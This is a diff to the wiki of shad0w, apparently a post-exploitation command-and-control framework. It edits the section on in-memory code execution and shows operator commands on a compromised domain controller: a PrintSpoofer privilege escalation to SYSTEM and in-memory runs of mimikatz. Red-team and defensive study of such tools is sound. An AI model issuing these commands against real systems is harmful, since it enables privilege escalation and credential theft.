@@ -32,6 +32,7 @@
 * [File System](https://github.com/bats3c/shad0w/wiki#file-system)  
 * [Process Management](https://github.com/bats3c/shad0w/wiki#process-management)  
 * [Privilege Escalation](https://github.com/bats3c/shad0w/wiki#privilege-escalation)  
+* [In Memory Code Execution](https://github.com/bats3c/shad0w/wiki#in-memory-code-execution)  
 ***
 
 # Introduction
@@ -369,13 +370,15 @@ shad0w(LOCAL SERVICE@DC01) ≫ elevate -c system_printspoofer
 shad0w(LOCAL SERVICE@DC01) ≫ elevate -u system_printspoofer
 ```
 
-### In-Memory Code Execution
+### In Memory Code Execution
 
-It's possible to execute .NET assemblies, EXEs, DLLs, VBS, JS or XSLs files inside memory. This is possible via the execute command. The file must be passed via the -f flag and any arguments via the -p flag
+Use `execute` to execute .NET assemblies, EXEs, DLLs, VBS, JS or XSLs files in memory.  
+The file must be passed with the -f flag and any arguments with the -p flag.
 
+```
 shad0w(SYSTEM@DC01) ≫ execute -f bin/mimikatz.x64.exe
 shad0w(SYSTEM@DC01) ≫ execute -f bin/mimikatz.x64.exe -p coffee
-shad0w_execute
+```
 
 ## Socks Proxy
 
